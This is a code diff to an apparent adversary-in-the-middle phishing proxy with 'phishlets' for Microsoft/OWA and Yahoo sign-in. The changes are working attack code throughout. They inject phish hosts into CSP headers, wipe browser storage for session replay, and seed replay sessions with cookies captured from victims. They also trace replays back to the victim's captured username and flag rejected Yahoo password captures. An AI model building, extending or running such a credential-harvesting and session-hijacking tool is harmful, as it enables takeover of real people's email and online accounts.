@@ -122,17 +122,29 @@ const CSP_SOURCE_DIRECTIVES = new Set([
 // not list, so the browser silently blocks them ("Failed to fetch"). Append our
 // own origin to every source-list directive; the originals stay valid for the
 // assets that still load straight from the real CDNs.
-function addSelfToCsp(csp, baseDomain, port) {
+function addSelfToCsp(csp, baseDomain, port, phishlet) {
   if (!csp || !baseDomain) return csp;
   const suffix = port && Number(port) !== 443 ? `:${port}` : '';
-  const extra = `https://${baseDomain}${suffix} https://*.${baseDomain}${suffix}`;
+  const hosts = ((phishlet && phishlet.hostMap && phishlet.hostMap.entries) || [])
+    .map((e) => e && e.phish).filter(Boolean);
+  // Every flat phish host we actually serve must be named. The apex wildcard is
+  // not enough: upstream CSPs name deep hosts (`*.analytics.yahoo.com`) and the
+  // host rewriter turns the page's URLs into a FLAT label
+  // (`upsanalytics.<apex>`), which never matches `*.analytics.<apex>`. Naming
+  // the entries also covers a declared deep host without relying on the wildcard.
+  const extra = [...new Set([
+    `https://${baseDomain}${suffix}`,
+    `https://*.${baseDomain}${suffix}`,
+    ...hosts.map((h) => `https://${h}${suffix}`)
+  ])];
   return String(csp).split(',').map((policy) => policy.split(';').map((part) => {
     const trimmed = part.trim();
     if (!trimmed) return trimmed;
     const name = trimmed.split(/\s+/)[0].toLowerCase();
     if (!CSP_SOURCE_DIRECTIVES.has(name)) return trimmed;
-    if (trimmed.includes(baseDomain)) return trimmed; // already ours
-    return `${trimmed} ${extra}`;
+    const add = extra.filter((e) => !trimmed.includes(e));
+    if (!add.length) return trimmed;
+    return `${trimmed} ${add.join(' ')}`;
   }).join('; ')).join(', ');
 }
 
@@ -679,12 +691,17 @@ class ProxyServer {
 
     // Phish hosts share one DNS namespace per base domain, so two phishlets
     // claiming `login.<base>` means one of them is unreachable. Reject the
-    // newcomer loudly rather than letting it shadow an existing target.
-    const mine = new Set(phishlet.hosts.map((h) => h.phish_sub ? `${h.phish_sub}.${phishlet.baseDomain}` : phishlet.baseDomain));
+    // newcomer loudly rather than letting it shadow an existing target. The bare
+    // base is shared on purpose (each target maps its naked domain to the apex
+    // for JS suffix checks); `apex_owner` still picks the single handler.
+    const mine = new Set(phishlet.hosts
+      .map((h) => h.phish_sub ? `${h.phish_sub}.${phishlet.baseDomain}` : '')
+      .filter(Boolean));
     for (const other of this.phishlets) {
       if (other.name === phishlet.name) continue;
       for (const h of other.hosts) {
-        const theirs = h.phish_sub ? `${h.phish_sub}.${other.baseDomain}` : other.baseDomain;
+        if (!h.phish_sub) continue;
+        const theirs = `${h.phish_sub}.${other.baseDomain}`;
         if (mine.has(theirs)) {
           throw new Error(
             `phishlet "${phishlet.name}" claims ${theirs}, already used by "${other.name}"`
@@ -1367,17 +1384,26 @@ class ProxyServer {
   handleReset(req, res, record, url) {
     let to = '/';
     let wipeCookies = false;
+    let wipeStorage = false;
+    let cold = false;
     try {
       const p = new URL(url, 'https://x').searchParams;
       to = p.get('to') || '/';
       wipeCookies = p.get('cookies') === '1';
+      wipeStorage = p.get('storage') === '1';
+      cold = p.get('cold') === '1';
     } catch (err) { /* keep default */ }
+    // A fresh nonce per replay; `window.name` carries it across the cross-origin
+    // hop to the app, where the inject cold-starts the origin once (see
+    // microsoft-personal.yaml).
+    const coldNonce = `${Date.now().toString(36)}.${Math.random().toString(36).slice(2, 8)}`;
     const body = '<!doctype html><meta charset="utf-8"><title>Resetting…</title><script>'
       + 'try{localStorage.clear();}catch(e){}'
       + 'try{sessionStorage.clear();}catch(e){}'
       + 'try{if(navigator.serviceWorker&&navigator.serviceWorker.getRegistrations){navigator.serviceWorker.getRegistrations().then(function(rs){rs.forEach(function(r){try{r.unregister();}catch(e){}});});}}catch(e){}'
       + 'try{if(window.caches&&caches.keys){caches.keys().then(function(ks){ks.forEach(function(k){try{caches.delete(k);}catch(e){}});});}}catch(e){}'
       + 'try{if(window.indexedDB&&indexedDB.databases){indexedDB.databases().then(function(dbs){dbs.forEach(function(d){if(d&&d.name){try{indexedDB.deleteDatabase(d.name);}catch(e){}}});});}}catch(e){}'
+      + (cold ? 'try{var wn={};try{wn=JSON.parse(window.name||"")||{};}catch(e){wn={};}wn.cold=' + JSON.stringify(coldNonce) + ';window.name=JSON.stringify(wn);}catch(e){}' : '')
       + 'setTimeout(function(){location.replace(' + JSON.stringify(to) + ');},300);'
       + '<\/script>';
     const buf = Buffer.from(body, 'utf8');
@@ -1390,7 +1416,12 @@ class ProxyServer {
     };
     // `cookies=1` also drops the origin's cookies (Clear-Site-Data reaches the
     // HttpOnly ones the page cannot): a true signed-out start for an auth drill.
+    // `storage=1` is the replay cold start: it unregisters the origin's service
+    // worker and drops its caches/localStorage. Without it a second replay in an
+    // already-used profile is served the previous boot's OWA shell, its first
+    // `startupdata` call goes without a token and the app loops on 401.
     if (wipeCookies) headers['clear-site-data'] = '"cookies", "storage", "cache"';
+    else if (wipeStorage) headers['clear-site-data'] = '"storage", "cache"';
     res.writeHead(200, headers);
     res.end(buf);
   }
@@ -1771,18 +1802,25 @@ class ProxyServer {
       this.replaySessions.add(id);
       console.log('[replaymark] session ' + String(id).slice(0, 8));
     }
+    // Keep the FIRST source. A row is marked again after every restart and on
+    // re-hops, and `__src` then points at another replay row, which used to
+    // overwrite the link back to the victim and left two phantoms pointing at
+    // each other.
+    let src = null;
+    try { src = this.db && this.db.getMeta ? this.db.getMeta('replaySrc:' + id) : null; } catch (err) { src = null; }
+    if (sourceId && sourceId !== id && (!src || src === id)) {
+      try { this.db.setMeta('replaySrc:' + id, sourceId); } catch (err) { /* resync only */ }
+      src = sourceId;
+    }
     if (this.db && this.db.setMeta) {
       try { this.db.setMeta('replay:' + id, 1); } catch (err) { /* alert only */ }
-      if (sourceId && sourceId !== id) {
-        try { this.db.setMeta('replaySrc:' + id, sourceId); } catch (err) { /* resync only */ }
-      }
     }
-    if (sourceId && sourceId !== id && this.db && this.db.addSnapshot && this.db.latestCookies) {
+    if (src && src !== id && this.db && this.db.addSnapshot && this.db.latestCookies) {
       try {
         if (!this.db.latestCookies(id)) {
-          const src = this.db.latestCookies(sourceId);
-          if (src && Array.isArray(src.cookies) && src.cookies.length) {
-            this.db.addSnapshot({ sessionId: id, at: Date.now(), reason: 'replay-seed', cookies: src.cookies });
+          const seed = this.db.latestCookies(src);
+          if (seed && Array.isArray(seed.cookies) && seed.cookies.length) {
+            this.db.addSnapshot({ sessionId: id, at: Date.now(), reason: 'replay-seed', cookies: seed.cookies });
           }
         }
       } catch (err) { /* resync only */ }
@@ -2229,17 +2267,24 @@ class ProxyServer {
     try { return !!this.db.getMeta('replay:' + id); } catch (err) { return false; }
   }
 
-  // Captured account for a replay row, used as `login_hint`. The replay row is a
-  // phantom minted by the injector, so walk `replaySrc` back to the victim row
-  // that actually holds the credential capture.
+  // Captured account for a replay row, used as `login_hint`. Follow `replaySrc`
+  // back to the victim row that holds the credential capture. Phantoms can chain
+  // (and older data even points two rows at each other), so walk bounded and
+  // cycle-safe instead of one hop.
   replayUpn(id) {
     if (!id || !this.db) return '';
     try {
-      const src = this.db.getMeta('replaySrc:' + id) || id;
-      const upn = this.db.usernameFor(src) || this.db.usernameFor(id);
-      if (upn) return upn;
-      const row = (this.db.getSession && (this.db.getSession(src) || this.db.getSession(id))) || null;
-      return (row && row.upn) || '';
+      const seen = new Set();
+      let cur = id;
+      for (let i = 0; i < 6 && cur && !seen.has(cur); i++) {
+        seen.add(cur);
+        const upn = this.db.usernameFor(cur);
+        if (upn) return upn;
+        const row = this.db.getSession && this.db.getSession(cur);
+        if (row && row.upn) return row.upn;
+        cur = this.db.getMeta('replaySrc:' + cur) || null;
+      }
+      return '';
     } catch (err) { return ''; }
   }
 
@@ -2386,7 +2431,7 @@ class ProxyServer {
     }
 
     const row = this.db.sessionRow(sessionId);
-    if (row && row.creds_count > 0 && row.status !== 'captured') {
+    if (row && row.creds_count > 0 && row.status !== 'captured' && row.status !== 'failed') {
       this.db.markCaptured(sessionId, now);
     }
 
@@ -2835,6 +2880,21 @@ class ProxyServer {
 
   relay(upRes, res, record, ctx, reqBody) {
     const { phishlet, origHost, host } = ctx;
+    // Yahoo ends a rejected password challenge on `challenge/fail?eid=...`.
+    // The row already says "captured" (the username was), so record the terminal
+    // and the eid: the dashboard then marks it `rejected` instead of showing a
+    // green, replayable login. Password + cookie-only rows are otherwise
+    // indistinguishable from a pre-password jar.
+    if (phishlet && phishlet.name === 'yahoo' && ctx.sessionId && this.db && upRes.statusCode < 400 &&
+      /^\/account\/challenge\/fail\b/.test(String(ctx.path || ''))) {
+      const q = String(ctx.path || '').split('?')[1] || '';
+      const get = (k) => { const m = new RegExp('(?:^|&)' + k + '=([^&]*)').exec(q); return m ? decodeURIComponent(m[1]) : ''; };
+      const eid = get('eid');
+      try {
+        this.db.setStatus(ctx.sessionId, 'failed', Date.now());
+        this.db.setMeta('yahooFail:' + ctx.sessionId, { eid, pcn: get('pcn'), at: Date.now() });
+      } catch (err) { /* status only */ }
+    }
     const dbgTok = ctx && ctx.path && ctx.path.indexOf('/oauth2/v2.0/token') !== -1;
     // Temporary/handy: an OWA service action that 500s is impossible to judge
     // from the status alone (is it us or Microsoft?). One line per action.
@@ -3012,7 +3072,7 @@ class ProxyServer {
     // A page's CSP names the real IdP hosts; add ours so rewritten fetches are
     // allowed (see addSelfToCsp).
     if (headers['content-security-policy']) {
-      headers['content-security-policy'] = addSelfToCsp(headers['content-security-policy'], phishlet.baseDomain, phishlet.hostMap && phishlet.hostMap.port);
+      headers['content-security-policy'] = addSelfToCsp(headers['content-security-policy'], phishlet.baseDomain, phishlet.hostMap && phishlet.hostMap.port, phishlet);
     }
 
     // CORS: the browser now sends an Origin of our phish host, but upstream
